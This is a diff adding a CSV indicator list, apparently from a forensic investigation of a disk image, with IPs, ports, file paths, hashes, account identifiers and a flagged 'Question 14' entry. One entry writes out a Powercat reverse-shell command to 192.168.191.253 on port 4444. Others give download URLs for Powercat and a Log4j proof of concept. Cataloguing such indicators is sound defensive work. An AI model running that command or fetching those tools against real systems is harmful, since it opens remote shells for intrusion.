@@ -1,0 +1,18 @@
+type,indicator,context,verdict,report_section
+ip,192.168.191.253,Destination in the decoded command,suspicious,Indicators
+port,4444,Reverse shell connection,suspicious,Indicators
+port,8000,Script download,suspicious,Indicators
+url,http://192.168.191.253:8000/powercat.ps1,Download address in the decoded command,suspicious,Indicators
+url,https://raw.githubusercontent.com/besimorhino/powercat/master/powercat.ps1,Public Powercat tool download,suspicious,Indicators
+url,https://github.com/xiajun325/apache-log4j-rce-poc.git,Log4j proof of concept,suspicious,Indicators
+command,powercat -c 192.168.191.253 -p 4444 -e cmd,Reverse shell; execution not confirmed,suspicious,Question 14
+filepath,/home/rafael/marshalsec/poc/powercat.ps1,Script on the disk image,suspicious,Indicators
+filepath,/home/rafael/marshalsec/poc/YXvySdGd.jpeg,Windows desktop image showing injection code,suspicious,Indicators
+software,zerotier-one,Legitimate VPN tool; use in the activity not proven,unverified,Question 6
+account,n30forever,Minecraft player name,suspicious,Indicators
+minecraft_uuid,8b0dec19-b463-477e-9548-eef20c861492,Minecraft account,suspicious,Indicators
+email,rafaelshell24@gmail.com,Username on guest Wi-Fi account,unverified,Indicators
+hostname,rshell-lenovo,Examined computer,reference,Question 3
+sha256,7F000D4C6270A3ECE830D8618C2AD1C27CC95287D4F38373C287D685A79911E1,Evidence file LenovoFinal.E01 (first segment only),reference,Step 3
+md5,508eca5a6408e017f12210ac1e163216,Verified disk image hash,reference,Step 4
+sha1,99c56ad44984d18dc0bd18a9e92d624a745e731b,Computed disk image hash,reference,Step 4
